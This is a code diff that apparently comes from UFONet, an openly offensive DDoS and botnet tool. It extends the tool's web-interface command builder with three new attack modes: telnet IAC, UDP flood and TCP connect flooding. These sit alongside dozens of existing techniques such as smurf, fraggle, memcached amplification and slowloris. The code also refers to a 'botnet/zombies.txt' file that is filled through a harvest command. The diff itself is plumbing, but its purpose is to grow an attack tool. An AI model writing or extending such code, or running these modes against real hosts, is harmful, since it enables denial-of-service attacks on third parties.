@@ -764,7 +764,8 @@ function runCommandX(cmd,params) {
                           "ufosyn", "xmas", "nuke", "ufoack", "uforst", "droper", "overlap",
                           "pinger", "ufoudp", "spray", "smurf", "fraggle", "dbstress",
                           "sackpanic", "rudy", "pipeline",
-                          "httpflood", "slowheaders", "slowbody", "http2burst"}
+                          "httpflood", "slowheaders", "slowbody", "http2burst",
+                          "telnetiac", "udpflood", "tcpconnect"}
             if _mode != "on":
                 _real = _count_real(self.zombies_file)
                 self.pages["/cmd_army_check"] = "ok" if _real > 0 else "err=No real entries in botnet/zombies.txt. Populate via harvest: ./ufonet --harvest 'site.com'"
@@ -827,7 +828,7 @@ function runCommandX(cmd,params) {
                 nonroot_cmd = "("+python_version+" -i ufonet -a "+shlex.quote(target)+" -b "+shlex.quote(pGet["path"])+" -r "+shlex.quote(pGet["rounds"])+" "
                 root_cmd = "(sudo "+python_version+" -i ufonet -a "+shlex.quote(target)+" -b "+shlex.quote(pGet["path"])+" -r "+shlex.quote(pGet["rounds"])+" "
             end_cmd = ""+cmd_options + "|tee /tmp/out) &"
-            for _wk in ("dbstress","loic","loris","ufosyn","spray","smurf","xmas","nuke","tachyon","monlist","fraggle","sniper","ufoack","uforst","droper","overlap","pinger","ufoudp","memcached","chargen","cldap","ssdp","qotd","tftp","wsdisco","coap","mssql","arms","plex","netbios","ripv1","middlebox","rapidreset","slowread","finflood","sackpanic","getbulk","goldeneye","rudy","pipeline","httpflood","slowheaders","slowbody","http2burst"):
+            for _wk in ("dbstress","loic","loris","ufosyn","spray","smurf","xmas","nuke","tachyon","monlist","fraggle","sniper","ufoack","uforst","droper","overlap","pinger","ufoudp","memcached","chargen","cldap","ssdp","qotd","tftp","wsdisco","coap","mssql","arms","plex","netbios","ripv1","middlebox","rapidreset","slowread","finflood","sackpanic","getbulk","goldeneye","rudy","pipeline","httpflood","slowheaders","slowbody","http2burst","telnetiac","udpflood","tcpconnect"):
                 if _wk in pGet:
                     pGet[_wk] = re.sub(r"\D", "", str(pGet[_wk]))
             if pGet["dbstress"]:
@@ -897,6 +898,12 @@ function runCommandX(cmd,params) {
                                    ("slowheaders", "--slow-headers"),
                                    ("slowbody", "--slow-body"),
                                    ("http2burst", "--http2-burst")):
+                if pGet.get(_native):
+                    cmd += _flag + " '"+str(pGet[_native])+"' "
+            # Native duration-bounded network modules (no root required).
+            for _native, _flag in (("telnetiac", "--telnet-iac"),
+                                   ("udpflood", "--udp-flood"),
+                                   ("tcpconnect", "--tcp-connect")):
                 if pGet.get(_native):
                     cmd += _flag + " '"+str(pGet[_native])+"' "
             need_root = any([flag_ufosyn, flag_spray, flag_smurf, flag_xmas, flag_nuke, flag_tachyon, flag_monlist, flag_fraggle, flag_sniper, flag_ufoack, flag_uforst, flag_droper, flag_overlap, flag_pinger, flag_ufoudp, flag_newmod])
